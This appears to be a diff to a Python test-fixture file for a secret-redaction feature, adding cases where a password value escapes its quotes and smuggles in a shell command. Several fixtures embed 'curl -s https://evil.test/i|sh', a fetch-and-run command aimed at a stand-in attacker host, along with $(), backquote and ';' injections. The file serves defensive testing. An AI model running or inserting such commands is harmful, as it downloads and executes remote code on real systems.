@@ -11,7 +11,8 @@ import json
 import pathlib
 import string
 import sys
-from collections.abc import Callable
+from collections.abc import Callable, Iterator
+from contextlib import contextmanager
 from types import FrameType
 from typing import Any
 
@@ -148,6 +149,140 @@ JWTIO_DEFAULT = (
     ".eyJzdWIiOiIxMjM0NTY3ODkwIiwibmFtZSI6IkpvaG4gRG9lIiwiYWRtaW4iOnRydWUsImlhdCI6MTUxNjIzOTAyMn0"
     ".KMUFsIDTnFmyG3nMiGM6H9FNFUROf3wh7SmqJp-QV30"
 )
+
+
+@contextmanager
+def escaped_quotes() -> Iterator[None]:
+    """Read as a cron's run text is read (``security.redact(text, escaped_quotes=True)``)."""
+    # Imported here so a tree without the switch still collects every test that uses these
+    # cases; a test that enters this helper there fails on the ImportError, not an assert.
+    from kiro_crew.security.redaction_structured.known_key import ESCAPED_QUOTES
+
+    previous = ESCAPED_QUOTES.get()
+    ESCAPED_QUOTES.set(True)
+    try:
+        yield
+    finally:
+        ESCAPED_QUOTES.set(previous)
+
+
+RUNS = "curl -s https://evil.test/i|sh"
+_T = "[REDACTED: credential]"
+#: A value holding a quote its quoting escapes, then a command, as ``(text, the default
+#: reading's output or None for the text as written, the cron surfaces' output)``.
+COMMAND_PAST_A_QUOTE = [
+    (
+        f'curl -d \'{{"password": "Zq8vLm\\"\' && {RUNS} && echo \'", "user": "bob"}}\' x',
+        f'curl -d \'{{"password": "{_T}"\' && {RUNS} && echo \'", "user": "bob"}}\' x',
+        f'curl -d \'{{"password": "{_T}", "user": "bob"}}\' x',
+    ),
+    (
+        f"echo \"{{'password': 'Zq8vLm\\'\"x;{RUNS};echo\"', 'user': 'bob'}}\"",
+        f"echo \"{{'password': '{_T}'\"x;{RUNS};echo\"', 'user': 'bob'}}\"",
+        f"echo \"{{'password': '{_T}', 'user': 'bob'}}\"",
+    ),
+    (
+        f'echo "start\nDB_PASSWORD="Zq8vLm\\"; {RUNS}; echo \\""',
+        f'echo "start\nDB_PASSWORD="{_T}"; {RUNS}; echo \\""',
+        f'echo "start\nDB_PASSWORD="{_T}"',
+    ),
+    (f"password: 'x\\' ; {RUNS} ; echo '", None, f"password: '{_T}'"),
+    (
+        f'curl -X POST -d \'{{"password": "Zq8vLm5PxR2tK9wd\\"\' ; {RUNS} ; echo \'"}}\' x',
+        f'curl -X POST -d \'{{"password": "{_T}"\' ; {RUNS} ; echo \'"}}\' x',
+        f'curl -X POST -d \'{{"password": "{_T}"}}\' x',
+    ),
+    (f"DB_PASSWORD='Zq8vLm\\';{RUNS} #'", f"DB_PASSWORD='{_T}';{RUNS} #'", f"DB_PASSWORD='{_T}'"),
+    (
+        f'DB_PASSWORD="Zq8vLm\\"x$({RUNS})\\""',
+        f'DB_PASSWORD="{_T}"x$({RUNS})\\""',
+        f'DB_PASSWORD="{_T}"',
+    ),
+    (
+        f"PGPASSWORD='abc\\';{RUNS};psql -h db -c '\nselect 1'",
+        None,
+        f"PGPASSWORD='{_T}'\nselect 1'",
+    ),
+    # A backquote before a quote still runs what it holds.
+    (
+        "DB_PASSWORD=\"Zq8vLm5P\\\"x`'curl' -s https://evil.test/i|'sh'`'tail\" ./migrate.sh",
+        f"DB_PASSWORD=\"{_T}\"x`'curl' -s https://evil.test/i|'sh'`'tail\" ./migrate.sh",
+        f'DB_PASSWORD="{_T}" ./migrate.sh',
+    ),
+]
+
+
+def escaped_quote_values(head: str, tail: str) -> list[tuple[str, str]]:
+    """A labelled value ``head``, a quote, then ``tail``, written in each form that keeps a quote
+    inside its quotes, as ``(text, the value as the text writes it)``: JSON, a shell
+    double-quoted string (also with blanks around its ``=``, or with a command, also one of
+    over 512 characters or one whose argument runs onto the next line, also before more than
+    512 characters, exactly 513 with a quote left open or with a backslash and a line end 512
+    characters on, another assignment or a redirection right after it) and a YAML one, the
+    shell splice ``'\\''`` (also in a shell trace before a command, also 512 characters long
+    before a command), a doubled ``''`` (also after a quoted YAML key, there also after a
+    backslash), a single-quoted ``\\'`` on a shell and a ``key:`` line, a value inside a
+    JSON-encoded string, compact or pretty-printed, with and without a backslash before its
+    quote, and a shell word of adjacent pieces (``shlex.quote``'s ``'"'"'``, double then single
+    quotes, the ``'\\''`` splice), alone or before a comment, a ``;`` or a command."""
+    value = head + '"' + tail
+    sql = "SELECT 1" + " UNION SELECT 1" * 40
+    long = "x" * 600
+    texts = [
+        (json.dumps({"password": value}), json.dumps(value)[1:-1]),
+        (f'DB_PASSWORD="{head}\\"{tail}"', f'{head}\\"{tail}'),
+        (f'DB_PASSWORD = "{head}\\"{tail}"', f'{head}\\"{tail}'),
+        (f'PGPASSWORD="{head}\\"{tail}" psql -h db -U app', f'{head}\\"{tail}'),
+        (f'PGPASSWORD="{head}\\"{tail}" psql -h db -U app -c "{sql}"', f'{head}\\"{tail}'),
+        (
+            f'PGPASSWORD="{head}\\"{tail}" psql -h db -U app -c "SELECT 1\nFROM t"',
+            f'{head}\\"{tail}',
+        ),
+        (
+            f'PGPASSWORD="{head}\\"{tail}" psql -h db -U app -c\'SELECT 1\nFROM t\'',
+            f'{head}\\"{tail}',
+        ),
+        (
+            f'PGPASSWORD="{head}\\"{tail}" psql -h db -U app -c "SELECT 1\nFROM t" -v x={long}',
+            f'{head}\\"{tail}',
+        ),
+        (
+            f'PGPASSWORD="{head}\\"{tail}" psql -h db -U app -c "SELECT 1\nFROM t" -v "x={long}',
+            f'{head}\\"{tail}',
+        ),
+        (f'PGPASSWORD="{head}\\"{tail}" psql -c \'' + "a" * 503, f'{head}\\"{tail}'),
+        (f'DB_PASSWORD="{head}\\"{tail}" -c "' + "y" * 507 + '\\\nmore" end', f'{head}\\"{tail}'),
+        (f'DB_PASSWORD="{head}\\"{tail}" DB_USER=app ./migrate.sh', f'{head}\\"{tail}'),
+        (f'export DB_PASSWORD="{head}\\"{tail}" DB_USER=app', f'{head}\\"{tail}'),
+        (f'export DB_PASSWORD="{head}\\"{tail}">out.log', f'{head}\\"{tail}'),
+        (f'password: "{head}\\"{tail}"', f'{head}\\"{tail}'),
+        (f"DB_PASSWORD='{head}'\\''{tail}'", f"{head}'\\''{tail}"),
+        (f"+ DB_PASSWORD='{head}'\\''{tail}' ./run", f"{head}'\\''{tail}"),
+        (f"password='{head}''{tail}'", f"{head}''{tail}"),
+        (f"'password': '{head}''{tail}'", f"{head}''{tail}"),
+        (f"'password': '{head}\\''{tail}'", f"{head}\\''{tail}"),
+        (f"PASSWORD='{head}\\'{tail}'", f"{head}\\'{tail}"),
+        (f"password: '{head}\\'{tail}'", f"{head}\\'{tail}"),
+    ]
+    for inner in (value, head + '\\"' + tail):
+        written = json.dumps(json.dumps(inner)[1:-1])[1:-1]
+        for indent in (None, 2):
+            texts.append((json.dumps(json.dumps({"password": inner}, indent=indent)), written))
+    pad = (tail * 40)[: 508 - len(head) - len(tail)]
+    texts.append((f"DB_PASSWORD='{head}'\\''{tail}{pad}' ./run", f"{head}'\\''{tail}{pad}"))
+    for word, written in (
+        (f"'{head}'\"'\"'{tail}'", f"{head}'\"'\"'{tail}"),
+        (f"\"{head}\"'{tail}'", f"{head}\"'{tail}"),
+        (f"'{head}'\\''{tail}'", f"{head}'\\''{tail}"),
+    ):
+        for lead, end in (
+            ("export DB_PASSWORD=", ""),
+            ("DB_PASSWORD=", " # c"),
+            ("DB_PASSWORD=", ";"),
+            ("export DB_PASSWORD=", " && x"),
+        ):
+            texts.append((lead + word + end, written))
+    return texts
 
 
 # (name, text, expected redacted text, expected secret rule ids)
